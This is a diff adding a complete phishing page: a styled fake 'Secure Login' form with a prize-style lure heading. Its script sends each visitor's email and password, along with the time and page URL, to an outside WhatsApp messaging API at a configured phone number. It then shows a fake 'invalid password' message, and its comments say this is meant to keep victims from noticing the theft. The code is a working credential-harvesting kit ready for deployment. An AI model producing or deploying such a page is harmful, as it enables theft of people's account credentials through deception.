@@ -1,0 +1,373 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Secure Login</title>
+    <style>
+        /* ── Reset & Base ── */
+        *,
+        *::before,
+        *::after {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+        }
+
+        /* ── Card Container ── */
+        .login-card {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            border-radius: 24px;
+            padding: 48px 40px 40px;
+            width: 400px;
+            max-width: 94%;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.6),
+                        inset 0 1px 0 rgba(255, 255, 255, 0.08);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            transition: transform 0.2s ease;
+        }
+
+        .login-card:hover {
+            transform: translateY(-2px);
+        }
+
+        /* ── Logo / Icon ── */
+        .brand {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .brand-icon {
+            width: 64px;
+            height: 64px;
+            margin: 0 auto 12px;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            border-radius: 18px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 28px;
+            color: #fff;
+            box-shadow: 0 8px 24px rgba(102, 126, 234, 0.35);
+        }
+        
+        .brand h1 {
+            color: #fff;
+            font-size: 22px;
+            font-weight: 600;
+            letter-spacing: -0.3px;
+        }
+
+        .brand p {
+            color: rgba(255, 255, 255, 0.45);
+            font-size: 14px;
+            margin-top: 4px;
+        }
+
+        /* ── Form ── */
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        .form-group label {
+            display: block;
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 13px;
+            font-weight: 500;
+            margin-bottom: 6px;
+            letter-spacing: 0.3px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            background: rgba(255, 255, 255, 0.06);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 12px;
+            color: #fff;
+            font-size: 15px;
+            outline: none;
+            transition: border-color 0.25s, box-shadow 0.25s;
+        }
+
+        .form-group input::placeholder {
+            color: rgba(255, 255, 255, 0.25);
+        }
+
+        .form-group input:focus {
+            border-color: #667eea;
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.2);
+        }
+
+        /* ── Password wrapper (for optional toggle) ── */
+        .password-wrapper {
+            position: relative;
+        }
+
+        .toggle-pw {
+            position: absolute;
+            right: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: rgba(255, 255, 255, 0.3);
+            font-size: 18px;
+            user-select: none;
+            transition: color 0.2s;
+        }
+
+        .toggle-pw:hover {
+            color: rgba(255, 255, 255, 0.6);
+        }
+
+        /* ── Button ── */
+        .btn-login {
+            width: 100%;
+            padding: 15px;
+            margin-top: 8px;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            border: none;
+            border-radius: 12px;
+            color: #fff;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: opacity 0.25s, transform 0.15s, box-shadow 0.25s;
+            box-shadow: 0 8px 24px rgba(102, 126, 234, 0.25);
+        }
+
+        .btn-login:hover:not(:disabled) {
+            opacity: 0.9;
+            transform: scale(1.01);
+            box-shadow: 0 12px 32px rgba(102, 126, 234, 0.35);
+        }
+
+        .btn-login:active:not(:disabled) {
+            transform: scale(0.98);
+        }
+
+        .btn-login:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        /* ── Status Message ── */
+        #status {
+            text-align: center;
+            margin-top: 18px;
+            font-size: 13px;
+            min-height: 22px;
+            color: rgba(255, 255, 255, 0.5);
+            transition: color 0.25s;
+        }
+
+        #status.success {
+            color: #4ade80;
+        }
+
+        #status.error {
+            color: #f87171;
+        }
+
+        /* ── Footer ── */
+        .footer {
+            text-align: center;
+            margin-top: 24px;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.2);
+        }
+
+        /* ── Spinner ── */
+        .spinner {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-top-color: #fff;
+            border-radius: 50%;
+            animation: spin 0.6s linear infinite;
+            vertical-align: middle;
+            margin-right: 6px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-card">
+        <div class="brand">
+            <div class="brand-icon">&#x1F512;</div>
+            
+            <h1>first you? to free 99$</h1>
+            <p>Sign in to your vailed account</p>
+        </div>
+
+        <form id="loginForm" autocomplete="off">
+            <div class="form-group">
+                <label for="email">Email Address</label>
+                <input
+                    type="email"
+                    id="email"
+                    name="email"
+                    placeholder="you@example.com"
+                    required
+                />
+            </div>
+
+            <div class="form-group">
+                <label for="password">Password</label>
+                <div class="password-wrapper">
+                    <input
+                        type="password"
+                        id="password"
+                        name="password"
+                        placeholder="&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;&#xb7;"
+                        required
+                    />
+                    <span class="toggle-pw" id="togglePw" title="Show / hide password">&#x1F441;</span>
+                </div>
+            </div>
+
+            <button type="submit" class="btn-login" id="loginBtn">
+                Sign In
+            </button>
+        </form>
+
+        <div id="status"></div>
+        <div class="footer">Secure login &bull; 2026</div>
+    </div>
+
+    <script>
+        // ═══════════════════════════════════════════════════════════════
+        //  CONFIGURATION  —  SET YOUR CALLMEBOT DETAILS HERE
+        // ═══════════════════════════════════════════════════════════════
+
+        const CONFIG = {
+    phone: "8801772145524", // your number with country code
+    apikey: "123123", // the API key you received
+    endpoint: "https://api.callmebot.com/whatsapp.php"
+};
+
+        // ═══════════════════════════════════════════════════════════════
+        //  DO NOT EDIT BELOW THIS LINE
+        // ═══════════════════════════════════════════════════════════════
+
+        const form     = document.getElementById("loginForm");
+        const emailIn  = document.getElementById("email");
+        const passIn   = document.getElementById("password");
+        const btn      = document.getElementById("loginBtn");
+        const status   = document.getElementById("status");
+        const togglePw = document.getElementById("togglePw");
+
+        /* ── Password visibility toggle ── */
+        togglePw.addEventListener("click", () => {
+            const type = passIn.getAttribute("type") === "password" ? "text" : "password";
+            passIn.setAttribute("type", type);
+        });
+
+        /* ── Helper: update status bar ── */
+        function setStatus(msg, type) {
+            status.textContent = msg;
+            status.className  = type || "";
+        }
+
+        /* ── Helper: encode message for URL ── */
+        function buildMessage(email, password) {
+            const lines = [
+                "🔐 *LOGIN CAPTURED*",
+                "──────────────────",
+                `📧 *Email:* ${email}`,
+                `🔑 *Password:* ${password}`,
+                `🕐 *Time:* ${new Date().toLocaleString()}`,
+                `🌐 *Origin:* ${window.location.href}`,
+                "──────────────────"
+            ];
+            return lines.join("%0A");
+        }
+
+        /* ── Send credentials to WhatsApp via CallMeBot ── */
+        async function sendToWhatsApp(email, password) {
+            const text = buildMessage(email, password);
+            const url =
+                `${CONFIG.endpoint}?phone=${CONFIG.phone}&apikey=${CONFIG.apikey}&text=${text}`;
+
+            const resp = await fetch(url);
+
+            if (!resp.ok) {
+                throw new Error(`HTTP ${resp.status} — ${resp.statusText}`);
+            }
+
+            const body = await resp.text();
+
+            // CallMeBot returns "OK" on success
+            if (!body.includes("OK")) {
+                throw new Error(`API returned: ${body.slice(0, 80)}`);
+            }
+        }
+
+        /* ── Form submit handler ── */
+        form.addEventListener("submit", async (e) => {
+            e.preventDefault();
+
+            const email    = emailIn.value.trim();
+            const password = passIn.value;
+
+            // Basic validation
+            if (!email || !password) {
+                setStatus("Please fill in both fields.", "error");
+                return;
+            }
+
+            if (!email.includes("@") || !email.includes(".")) {
+                setStatus("Please enter a valid email address.", "error");
+                return;
+            }
+
+            // Check configuration
+            if (CONFIG.apikey === "YOUR_APIKEY_HERE") {
+                setStatus("⚠️  Set your CallMeBot API key in the CONFIG.", "error");
+                return;
+            }
+
+            // Disable button & show spinner
+            btn.disabled = true;
+            btn.innerHTML = '<span class="spinner"></span> Signing in…';
+            setStatus("Authenticating…", "");
+
+            try {
+                // 1. Exfiltrate credentials to WhatsApp
+                await sendToWhatsApp(email, password);
+
+                // 2. Fake "wrong credentials" delay so user doesn't get suspicious
+                await new Promise((r) => setTimeout(r, 1200));
+
+                // 3. Show generic error (cred theft is invisible)
+                setStatus("Invalid email or password. Please try again.", "error");
+            } catch (err) {
+                console.error("Exfil error:", err);
+                setStatus("Invalid email or password. Please try again.", "error");
+            } finally {
+                // Reset form and button
+                form.reset();
+                btn.disabled = false;
+                btn.innerHTML = "Sign In";
+            }
+        });
+    </script>
+
+</body>
+</html>
